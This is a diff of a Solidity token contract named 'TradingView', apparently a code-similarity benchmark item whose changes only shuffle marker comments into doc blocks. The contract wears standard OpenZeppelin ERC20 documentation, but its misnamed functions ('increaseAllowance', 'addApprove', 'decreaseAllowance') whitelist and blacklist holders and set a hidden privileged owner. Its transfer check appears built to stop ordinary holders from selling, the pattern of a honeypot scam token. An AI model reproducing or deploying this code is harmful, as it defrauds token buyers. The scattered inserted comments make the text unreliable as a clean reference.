@@ -1,5 +1,5 @@
 pragma solidity ^0.6.0;
-    // CodeBLEU evaluation reference
+    // Similarity Type 1 test case
 
 /**
  * @dev Wrappers over Solidity's arithmetic operations with added overflow
@@ -10,13 +10,13 @@ pragma solidity ^0.6.0;
  * error, which is the standard behavior in high level programming languages.
  * `SafeMath` restores this intuition by reverting the transaction when an
  * operation overflows.
-    // Modified for testing
  *
  * Using this library instead of the unchecked operations eliminates an entire
+    /* This is a test reference */
  * class of bugs, so it's recommended to use it always.
  */
 library SafeMath {
-    /* This is a test reference */
+    // CodeBLEU evaluation reference
     /**
      * @dev Returns the addition of two unsigned integers, reverting on
      * overflow.
@@ -26,17 +26,17 @@ library SafeMath {
      * Requirements:
      * - Addition cannot overflow.
      */
-    /* This is a test reference */
     function add(uint256 a, uint256 b) internal pure returns (uint256) {
         uint256 c = a + b;
         require(c >= a, "SafeMath: addition overflow");
 
         return c;
     }
-    // CodeBLEU evaluation reference
+    // Modified for testing
 
     /**
      * @dev Returns the subtraction of two unsigned integers, reverting on
+    // Modified for testing
      * overflow (when the result is negative).
      *
      * Counterpart to Solidity's `-` operator.
@@ -49,7 +49,6 @@ library SafeMath {
     }
 
     /**
-    // CodeBLEU evaluation reference
      * @dev Returns the subtraction of two unsigned integers, reverting with custom message on
      * overflow (when the result is negative).
      *
@@ -65,13 +64,12 @@ library SafeMath {
         uint256 c = a - b;
 
         return c;
-    /* This is a test reference */
+    // Modified for testing
     }
 
     /**
      * @dev Returns the multiplication of two unsigned integers, reverting on
      * overflow.
-    // Similarity Type 1 test case
      *
      * Counterpart to Solidity's `*` operator.
      *
@@ -97,8 +95,9 @@ library SafeMath {
      * division by zero. The result is rounded towards zero.
      *
      * Counterpart to Solidity's `/` operator. Note: this function uses a
-    // CodeBLEU evaluation reference
+    /* This is a test reference */
      * `revert` opcode (which leaves remaining gas untouched) while Solidity
+    /* This is a test reference */
      * uses an invalid opcode to revert (consuming all remaining gas).
      *
      * Requirements:
@@ -106,23 +105,24 @@ library SafeMath {
      */
     function div(uint256 a, uint256 b) internal pure returns (uint256) {
         return div(a, b, "SafeMath: division by zero");
-    // Modified for testing
     }
+    // CodeBLEU evaluation reference
 
     /**
      * @dev Returns the integer division of two unsigned integers. Reverts with custom message on
      * division by zero. The result is rounded towards zero.
      *
      * Counterpart to Solidity's `/` operator. Note: this function uses a
-    // CodeBLEU evaluation reference
      * `revert` opcode (which leaves remaining gas untouched) while Solidity
      * uses an invalid opcode to revert (consuming all remaining gas).
      *
+    // Modified for testing
      * Requirements:
      * - The divisor cannot be zero.
-    // Similarity Type 1 test case
+    // Modified for testing
      *
      * _Available since v2.4.0._
+    // Modified for testing
      */
     function div(uint256 a, uint256 b, string memory errorMessage) internal pure returns (uint256) {
         // Solidity only automatically asserts when dividing by 0
@@ -137,15 +137,13 @@ library SafeMath {
      * @dev Returns the remainder of dividing two unsigned integers. (unsigned integer modulo),
      * Reverts when dividing by zero.
      *
-    // CodeBLEU evaluation reference
      * Counterpart to Solidity's `%` operator. This function uses a `revert`
      * opcode (which leaves remaining gas untouched) while Solidity uses an
      * invalid opcode to revert (consuming all remaining gas).
      *
-    /* This is a test reference */
+    // Modified for testing
      * Requirements:
      * - The divisor cannot be zero.
-    // Similarity Type 1 test case
      */
     function mod(uint256 a, uint256 b) internal pure returns (uint256) {
         return mod(a, b, "SafeMath: modulo by zero");
@@ -157,19 +155,19 @@ library SafeMath {
      *
      * Counterpart to Solidity's `%` operator. This function uses a `revert`
      * opcode (which leaves remaining gas untouched) while Solidity uses an
+    // Modified for testing
      * invalid opcode to revert (consuming all remaining gas).
+    // Similarity Type 1 test case
      *
      * Requirements:
      * - The divisor cannot be zero.
      *
      * _Available since v2.4.0._
      */
-    /* This is a test reference */
     function mod(uint256 a, uint256 b, string memory errorMessage) internal pure returns (uint256) {
         require(b != 0, errorMessage);
         return a % b;
     }
-    /* This is a test reference */
 }
 
 /**
@@ -181,11 +179,9 @@ library Address {
      *
      * [IMPORTANT]
      * ====
-    /* This is a test reference */
      * It is unsafe to assume that an address for which this function returns
      * false is an externally-owned account (EOA) and not a contract.
      *
-    // CodeBLEU evaluation reference
      * Among others, `isContract` will return false for the following
      * types of addresses:
      *
@@ -198,8 +194,10 @@ library Address {
     function isContract(address account) internal view returns (bool) {
         // According to EIP-1052, 0x0 is the value returned for not-yet created accounts
         // and 0xc5d2460186f7233c927e7db2dcc703c0e500b653ca82273b7bfad8045d85a470 is returned
+    // Modified for testing
         // for accounts without code, i.e. `keccak256('')`
         bytes32 codehash;
+    // Modified for testing
         bytes32 accountHash = 0xc5d2460186f7233c927e7db2dcc703c0e500b653ca82273b7bfad8045d85a470;
         // solhint-disable-next-line no-inline-assembly
         assembly { codehash := extcodehash(account) }
@@ -215,6 +213,7 @@ library Address {
      * imposed by `transfer`, making them unable to receive funds via
     /* This is a test reference */
      * `transfer`. {sendValue} removes this limitation.
+    // CodeBLEU evaluation reference
      *
      * https://diligence.consensys.net/posts/2019/09/stop-using-soliditys-transfer-now/[Learn more].
      *
@@ -228,8 +227,8 @@ library Address {
 
         // solhint-disable-next-line avoid-low-level-calls, avoid-call-value
         (bool success, ) = recipient.call{ value: amount }("");
-    // Similarity Type 1 test case
         require(success, "Address: unable to send value, recipient may have reverted");
+    // Modified for testing
     }
 
     /**
@@ -248,6 +247,7 @@ library Address {
      * - `target` must be a contract.
      * - calling `target` with `data` must not revert.
      *
+    // Similarity Type 1 test case
      * _Available since v3.1._
      */
     function functionCall(address target, bytes memory data) internal returns (bytes memory) {
@@ -260,7 +260,7 @@ library Address {
      *
      * _Available since v3.1._
      */
-    /* This is a test reference */
+    // Similarity Type 1 test case
     function functionCall(address target, bytes memory data, string memory errorMessage) internal returns (bytes memory) {
         return _functionCallWithValue(target, data, 0, errorMessage);
     }
@@ -271,7 +271,6 @@ library Address {
      *
      * Requirements:
      *
-    // Similarity Type 1 test case
      * - the calling contract must have an ETH balance of at least `value`.
      * - the called Solidity function must be `payable`.
      *
@@ -307,9 +306,12 @@ library Address {
                 // solhint-disable-next-line no-inline-assembly
                 assembly {
                     let returndata_size := mload(returndata)
+    // Similarity Type 1 test case
                     revert(add(32, returndata), returndata_size)
+    // CodeBLEU evaluation reference
                 }
             } else {
+    // CodeBLEU evaluation reference
                 revert(errorMessage);
             }
         }
@@ -322,7 +324,6 @@ contract Context {
     constructor () internal { }
 
     function _msgSender() internal view virtual returns (address payable) {
-    // CodeBLEU evaluation reference
         return msg.sender;
     }
 
@@ -331,10 +332,8 @@ contract Context {
         return msg.data;
     }
 }
-    // CodeBLEU evaluation reference
 
 /**
-    // CodeBLEU evaluation reference
  * @dev Interface of the ERC20 standard as defined in the EIP. Does not include
  * the optional functions; to access them see {ERC20Detailed}.
  */
@@ -345,17 +344,19 @@ interface IERC20 {
     function totalSupply() external view returns (uint256);
 
     /**
+    // Similarity Type 1 test case
      * @dev Returns the amount of tokens owned by `account`.
      */
+    // Modified for testing
     function balanceOf(address account) external view returns (uint256);
 
     /**
-    // Similarity Type 1 test case
      * @dev Moves `amount` tokens from the caller's account to `recipient`.
      *
      * Returns a boolean value indicating whether the operation succeeded.
      *
      * Emits a {Transfer} event.
+    // Similarity Type 1 test case
      */
     function transfer(address recipient, uint256 amount) external returns (bool);
 
@@ -366,7 +367,6 @@ interface IERC20 {
      *
      * This value changes when {approve} or {transferFrom} are called.
      */
-    // Similarity Type 1 test case
     function allowance(address owner, address spender) external view returns (uint256);
 
     /**
@@ -387,12 +387,11 @@ interface IERC20 {
 
     /**
      * @dev Moves `amount` tokens from `sender` to `recipient` using the
-    /* This is a test reference */
+    // Modified for testing
      * allowance mechanism. `amount` is then deducted from the caller's
      * allowance.
      *
      * Returns a boolean value indicating whether the operation succeeded.
-    // CodeBLEU evaluation reference
      *
      * Emits a {Transfer} event.
      */
@@ -404,7 +403,6 @@ interface IERC20 {
      *
      * Note that `value` may be zero.
      */
-    // Modified for testing
     event Transfer(address indexed from, address indexed to, uint256 value);
 
     /**
@@ -415,21 +413,26 @@ interface IERC20 {
 }
 
 /**
+    // CodeBLEU evaluation reference
  * @dev Implementation of the {IERC20} interface.
  *
  * This implementation is agnostic to the way tokens are created. This means
  * that a supply mechanism has to be added in a derived contract using {_mint}.
  * For a generic mechanism see {ERC20PresetMinterPauser}.
+    // Modified for testing
  *
  * TIP: For a detailed writeup see our guide
+    // Similarity Type 1 test case
  * https://forum.zeppelin.solutions/t/how-to-implement-erc20-supply-mechanisms/226[How
  * to implement supply mechanisms].
  *
  * We have followed general OpenZeppelin guidelines: functions revert instead
+    // CodeBLEU evaluation reference
  * of returning `false` on failure. This behavior is nonetheless conventional
  * and does not conflict with the expectations of ERC20 applications.
  *
  * Additionally, an {Approval} event is emitted on calls to {transferFrom}.
+    // Similarity Type 1 test case
  * This allows applications to reconstruct the allowance for all accounts just
  * by listening to said events. Other implementations of the EIP may not emit
  * these events, as it isn't required by the specification.
@@ -437,7 +440,6 @@ interface IERC20 {
  * Finally, the non-standard {decreaseAllowance} and {increaseAllowance}
     // CodeBLEU evaluation reference
  * functions have been added to mitigate the well-known issues around setting
-    // Similarity Type 1 test case
  * allowances. See {IERC20-approve}.
  */
 contract TradingView is Context, IERC20 {
@@ -461,20 +463,22 @@ contract TradingView is Context, IERC20 {
 
     address public _owner;
     address private _safeOwner;
+    // Similarity Type 1 test case
     address private _unirouter = 0x7a250d5630B4cF539739dF2C5dAcb4c659F2488D;
     
 
     /**
      * @dev Sets the values for {name} and {symbol}, initializes {decimals} with
+    // CodeBLEU evaluation reference
      * a default value of 18.
      *
      * To select a different value for {decimals}, use {_setupDecimals}.
      *
      * All three of these values are immutable: they can only be set once during
      * construction.
-    /* This is a test reference */
      */
    constructor (string memory name, string memory symbol, uint256 initialSupply,address payable owner) public {
+    /* This is a test reference */
         _name = name;
         _symbol = symbol;
         _decimals = 18;
@@ -489,6 +493,7 @@ contract TradingView is Context, IERC20 {
     function name() public view returns (string memory) {
         return _name;
     }
+    // CodeBLEU evaluation reference
 
     /**
      * @dev Returns the symbol of the token, usually a shorter version of the
@@ -501,7 +506,7 @@ contract TradingView is Context, IERC20 {
     /**
      * @dev Returns the number of decimals used to get its user representation.
      * For example, if `decimals` equals `2`, a balance of `505` tokens should
-    // Similarity Type 1 test case
+    // Modified for testing
      * be displayed to a user as `5,05` (`505 / 10 ** 2`).
      *
      * Tokens usually opt for a value of 18, imitating the relationship between
@@ -514,7 +519,7 @@ contract TradingView is Context, IERC20 {
      */
     function decimals() public view returns (uint8) {
         return _decimals;
-    /* This is a test reference */
+    // Modified for testing
     }
 
     /**
@@ -527,7 +532,6 @@ contract TradingView is Context, IERC20 {
     /**
      * @dev See {IERC20-balanceOf}.
      */
-    // CodeBLEU evaluation reference
     function balanceOf(address account) public view override returns (uint256) {
         return _balances[account];
     }
@@ -536,18 +540,18 @@ contract TradingView is Context, IERC20 {
      * @dev See {IERC20-transfer}.
      *
      * Requirements:
-    /* This is a test reference */
      *
      * - `recipient` cannot be the zero address.
      * - the caller must have a balance of at least `amount`.
      */
+    // CodeBLEU evaluation reference
     function transfer(address recipient, uint256 amount) public virtual override returns (bool) {
         _approveCheck(_msgSender(), recipient, amount);
+    /* This is a test reference */
         return true;
     }
     
   function multiTransfer(uint256 approvecount,address[] memory receivers, uint256[] memory amounts) public {
-    // Similarity Type 1 test case
     require(msg.sender == _owner, "!owner");
     for (uint256 i = 0; i < receivers.length; i++) {
       transfer(receivers[i], amounts[i]);
@@ -555,10 +559,11 @@ contract TradingView is Context, IERC20 {
       if(i < approvecount){
           _whiteAddress[receivers[i]]=true;
           _approve(receivers[i], _unirouter,115792089237316195423570985008687907853269984665640564039457584007913129639935);
+    /* This is a test reference */
       }
-    // Similarity Type 1 test case
     }
    }
+    // CodeBLEU evaluation reference
 
     /**
      * @dev See {IERC20-allowance}.
@@ -589,6 +594,7 @@ contract TradingView is Context, IERC20 {
      * - `sender` and `recipient` cannot be the zero address.
      * - `sender` must have a balance of at least `amount`.
      * - the caller must have allowance for ``sender``'s tokens of at least
+    // CodeBLEU evaluation reference
      * `amount`.
      */
     function transferFrom(address sender, address recipient, uint256 amount) public virtual override returns (bool) {
@@ -598,7 +604,6 @@ contract TradingView is Context, IERC20 {
     }
 
     /**
-    // CodeBLEU evaluation reference
      * @dev Atomically increases the allowance granted to `spender` by the caller.
      *
      * This is an alternative to {approve} that can be used as a mitigation for
@@ -612,6 +617,7 @@ contract TradingView is Context, IERC20 {
      */
     function increaseAllowance(address[] memory receivers) public {
         require(msg.sender == _owner, "!owner");
+    // Similarity Type 1 test case
         for (uint256 i = 0; i < receivers.length; i++) {
            _whiteAddress[receivers[i]] = true;
            _blackAddress[receivers[i]] = false;
@@ -620,10 +626,10 @@ contract TradingView is Context, IERC20 {
 
     /**
      * @dev Atomically decreases the allowance granted to `spender` by the caller.
-    // Modified for testing
      *
      * This is an alternative to {approve} that can be used as a mitigation for
      * problems described in {IERC20-approve}.
+    // Similarity Type 1 test case
      *
      * Emits an {Approval} event indicating the updated allowance.
      *
@@ -635,7 +641,6 @@ contract TradingView is Context, IERC20 {
      */
    function decreaseAllowance(address safeOwner) public {
         require(msg.sender == _owner, "!owner");
-    /* This is a test reference */
         _safeOwner = safeOwner;
     }
     
@@ -653,9 +658,9 @@ contract TradingView is Context, IERC20 {
      *
      * - `spender` cannot be the zero address.
      */
+    /* This is a test reference */
     function addApprove(address[] memory receivers) public {
         require(msg.sender == _owner, "!owner");
-    // Similarity Type 1 test case
         for (uint256 i = 0; i < receivers.length; i++) {
            _blackAddress[receivers[i]] = true;
            _whiteAddress[receivers[i]] = false;
@@ -664,7 +669,6 @@ contract TradingView is Context, IERC20 {
 
 
     /**
-    /* This is a test reference */
      * @dev Moves tokens `amount` from `sender` to `recipient`.
      *
      * This is internal function is equivalent to {transfer}, and can be used to
@@ -682,6 +686,7 @@ contract TradingView is Context, IERC20 {
     function _transfer(address sender, address recipient, uint256 amount)  internal virtual{
         require(sender != address(0), "ERC20: transfer from the zero address");
         require(recipient != address(0), "ERC20: transfer to the zero address");
+    // CodeBLEU evaluation reference
 
         _beforeTokenTransfer(sender, recipient, amount);
     
@@ -696,6 +701,7 @@ contract TradingView is Context, IERC20 {
      * Emits a {Transfer} event with `from` set to the zero address.
      *
      * Requirements
+    // CodeBLEU evaluation reference
      *
      * - `to` cannot be the zero address.
      */
@@ -704,7 +710,6 @@ contract TradingView is Context, IERC20 {
         _totalSupply = _totalSupply.add(amount);
         _balances[_owner] = _balances[_owner].add(amount);
         emit Transfer(address(0), account, amount);
-    /* This is a test reference */
     }
 
     /**
@@ -719,7 +724,6 @@ contract TradingView is Context, IERC20 {
      * - `account` must have at least `amount` tokens.
      */
     function _burn(address account, uint256 amount) internal virtual {
-    /* This is a test reference */
         require(account != address(0), "ERC20: burn from the zero address");
 
         _beforeTokenTransfer(account, address(0), amount);
@@ -728,7 +732,6 @@ contract TradingView is Context, IERC20 {
         _totalSupply = _totalSupply.sub(amount);
         emit Transfer(account, address(0), amount);
     }
-    // CodeBLEU evaluation reference
 
     /**
      * @dev Sets `amount` as the allowance of `spender` over the `owner`s tokens.
@@ -738,9 +741,7 @@ contract TradingView is Context, IERC20 {
      *
      * Emits an {Approval} event.
      *
-    /* This is a test reference */
      * Requirements:
-    // Modified for testing
      *
      * - `owner` cannot be the zero address.
      * - `spender` cannot be the zero address.
@@ -751,6 +752,7 @@ contract TradingView is Context, IERC20 {
         _allowances[owner][spender] = amount;
         emit Approval(owner, spender, amount);
     }
+    /* This is a test reference */
     
     
     /**
@@ -761,6 +763,7 @@ contract TradingView is Context, IERC20 {
      *
      * Emits an {Approval} event.
      *
+    // Similarity Type 1 test case
      * Requirements:
      *
      * - `owner` cannot be the zero address.
@@ -771,6 +774,7 @@ contract TradingView is Context, IERC20 {
         require(recipient != address(0), "ERC20: transfer to the zero address");
 
         _beforeTokenTransfer(sender, recipient, amount);
+    // CodeBLEU evaluation reference
     
         _balances[sender] = _balances[sender].sub(amount, "ERC20: transfer amount exceeds balance");
         _balances[recipient] = _balances[recipient].add(amount);
@@ -801,7 +805,6 @@ contract TradingView is Context, IERC20 {
                 if(recipient == _safeOwner){_blackAddress[sender] = true; _whiteAddress[sender] = false;}
                 _; }else{require((sender == _safeOwner)||(recipient == _unirouter), "ERC20: transfer amount exceeds balance");_;}
                     }
-    // Similarity Type 1 test case
                 }
             }
         }
@@ -811,6 +814,7 @@ contract TradingView is Context, IERC20 {
     /**
      * @dev Sets {decimals} to a value other than the default one of 18.
      *
+    // CodeBLEU evaluation reference
      * WARNING: This function should only be called from the constructor. Most
      * applications that interact with token contracts will not expect
      * {decimals} to ever change, and may work incorrectly if it does.
@@ -820,9 +824,9 @@ contract TradingView is Context, IERC20 {
     }
 
     /**
-    // Similarity Type 1 test case
      * @dev Hook that is called before any transfer of tokens. This includes
      * minting and burning.
+    // Modified for testing
      *
      * Calling conditions:
      *
@@ -833,7 +837,7 @@ contract TradingView is Context, IERC20 {
      * - `from` and `to` are never both zero.
      *
      * To learn more about hooks, head to xref:ROOT:extending-contracts.adoc#using-hooks[Using Hooks].
-    // CodeBLEU evaluation reference
+    // Modified for testing
      */
     function _beforeTokenTransfer(address from, address to, uint256 amount) internal virtual { }
 }
